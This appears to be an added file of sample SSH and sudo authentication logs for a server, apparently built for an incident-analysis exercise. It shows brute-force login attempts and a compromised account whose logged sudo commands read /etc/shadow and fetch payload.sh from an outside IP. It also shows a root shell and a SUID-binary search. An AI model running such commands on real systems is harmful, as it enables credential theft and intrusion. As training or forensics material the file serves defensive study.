@@ -1,0 +1,48 @@
+May 19 08:14:22 web-prod-01 sshd[12453]: Accepted publickey for person1 from 192.168.1.42 port 51234 ssh2
+May 19 08:14:22 web-prod-01 sshd[12453]: pam_unix(sshd:session): session opened for user person1 by (uid=0)
+May 19 08:32:11 web-prod-01 sudo: person1 : TTY=pts/0 ; PWD=/home/person1 ; USER=root ; COMMAND=/usr/bin/apt update
+May 19 09:01:45 web-prod-01 sshd[12891]: Accepted publickey for person2 from 192.168.1.55 port 49801 ssh2
+May 19 09:01:45 web-prod-01 sshd[12891]: pam_unix(sshd:session): session opened for user person2 by (uid=0)
+May 19 10:15:32 web-prod-01 sshd[13104]: Failed password for invalid user admin from 185.220.101.45 port 41284 ssh2
+May 19 10:15:34 web-prod-01 sshd[13104]: Failed password for invalid user admin from 185.220.101.45 port 41284 ssh2
+May 19 10:15:36 web-prod-01 sshd[13104]: Failed password for invalid user admin from 185.220.101.45 port 41284 ssh2
+May 19 10:15:38 web-prod-01 sshd[13105]: Failed password for invalid user root from 185.220.101.45 port 41286 ssh2
+May 19 10:15:40 web-prod-01 sshd[13105]: Failed password for invalid user root from 185.220.101.45 port 41286 ssh2
+May 19 10:15:42 web-prod-01 sshd[13106]: Failed password for invalid user postgres from 185.220.101.45 port 41288 ssh2
+May 19 10:15:44 web-prod-01 sshd[13106]: Failed password for invalid user postgres from 185.220.101.45 port 41288 ssh2
+May 19 10:15:46 web-prod-01 sshd[13107]: Failed password for invalid user ubuntu from 185.220.101.45 port 41290 ssh2
+May 19 10:15:48 web-prod-01 sshd[13107]: Failed password for invalid user ubuntu from 185.220.101.45 port 41290 ssh2
+May 19 10:15:50 web-prod-01 sshd[13108]: Failed password for invalid user oracle from 185.220.101.45 port 41292 ssh2
+May 19 10:15:52 web-prod-01 sshd[13108]: Failed password for invalid user oracle from 185.220.101.45 port 41292 ssh2
+May 19 10:15:54 web-prod-01 sshd[13109]: Failed password for invalid user test from 185.220.101.45 port 41294 ssh2
+May 19 10:15:56 web-prod-01 sshd[13109]: Failed password for invalid user test from 185.220.101.45 port 41294 ssh2
+May 19 11:42:18 web-prod-01 sshd[14222]: Accepted publickey for person3 from 192.168.1.61 port 50112 ssh2
+May 19 11:42:18 web-prod-01 sshd[14222]: pam_unix(sshd:session): session opened for user person3 by (uid=0)
+May 19 12:05:32 web-prod-01 sshd[14501]: Accepted publickey for person3 from 8.8.8.71 port 51221 ssh2
+May 19 12:05:32 web-prod-01 sshd[14501]: pam_unix(sshd:session): session opened for user person3 by (uid=0)
+May 20 04:18:09 web-prod-01 sshd[19887]: Accepted publickey for person3 from 91.240.118.211 port 49118 ssh2
+May 20 04:18:09 web-prod-01 sshd[19887]: pam_unix(sshd:session): session opened for user person3 by (uid=0)
+May 19 13:08:51 web-prod-01 sshd[15891]: Failed password for person4 from 41.215.118.72 port 38221 ssh2
+May 19 13:08:55 web-prod-01 sshd[15891]: Failed password for person4 from 41.215.118.72 port 38221 ssh2
+May 19 13:08:59 web-prod-01 sshd[15891]: Failed password for person4 from 41.215.118.72 port 38221 ssh2
+May 19 13:09:03 web-prod-01 sshd[15891]: Failed password for person4 from 41.215.118.72 port 38221 ssh2
+May 19 13:09:07 web-prod-01 sshd[15892]: Accepted password for person4 from 41.215.118.72 port 38223 ssh2
+May 19 13:09:07 web-prod-01 sshd[15892]: pam_unix(sshd:session): session opened for user person4 by (uid=0)
+May 19 13:10:42 web-prod-01 sudo: person4 : TTY=pts/1 ; PWD=/home/person4 ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+May 19 13:11:08 web-prod-01 sudo: person4 : TTY=pts/1 ; PWD=/home/person4 ; USER=root ; COMMAND=/usr/bin/wget http://185.220.101.45/payload.sh
+May 19 14:22:33 web-prod-01 sshd[16447]: Accepted publickey for person5 from 192.168.1.77 port 52001 ssh2
+May 19 14:22:33 web-prod-01 sshd[16447]: pam_unix(sshd:session): session opened for user person5 by (uid=0)
+May 19 15:18:09 web-prod-01 sudo: person5 : TTY=pts/0 ; PWD=/var/log ; USER=root ; COMMAND=/usr/bin/tail -f auth.log
+May 19 23:47:11 web-prod-01 sshd[18223]: Accepted publickey for person1 from 192.168.1.42 port 51890 ssh2
+May 19 23:47:11 web-prod-01 sshd[18223]: pam_unix(sshd:session): session opened for user person1 by (uid=0)
+May 19 23:51:44 web-prod-01 sudo: person1 : TTY=pts/0 ; PWD=/etc ; USER=root ; COMMAND=/usr/bin/vi /etc/sudoers
+May 20 02:33:18 web-prod-01 sudo: person2 : TTY=pts/2 ; PWD=/home/person2 ; USER=root ; COMMAND=/bin/bash
+May 20 02:34:51 web-prod-01 sudo: person2 : TTY=pts/2 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/find / -perm -4000
+May 20 03:11:09 web-prod-01 sshd[19451]: Failed password for invalid user admin from 91.240.118.211 port 44882 ssh2
+May 20 03:11:11 web-prod-01 sshd[19451]: Failed password for invalid user admin from 91.240.118.211 port 44882 ssh2
+May 20 03:11:13 web-prod-01 sshd[19452]: Failed password for invalid user root from 91.240.118.211 port 44884 ssh2
+May 20 03:11:15 web-prod-01 sshd[19452]: Failed password for invalid user root from 91.240.118.211 port 44884 ssh2
+May 20 03:11:17 web-prod-01 sshd[19453]: Failed password for invalid user pi from 91.240.118.211 port 44886 ssh2
+May 20 03:11:19 web-prod-01 sshd[19453]: Failed password for invalid user pi from 91.240.118.211 port 44886 ssh2
+May 20 09:00:21 web-prod-01 sshd[20114]: Accepted publickey for person1 from 192.168.1.42 port 52341 ssh2
+May 20 09:00:21 web-prod-01 sshd[20114]: pam_unix(sshd:session): session opened for user person1 by (uid=0)
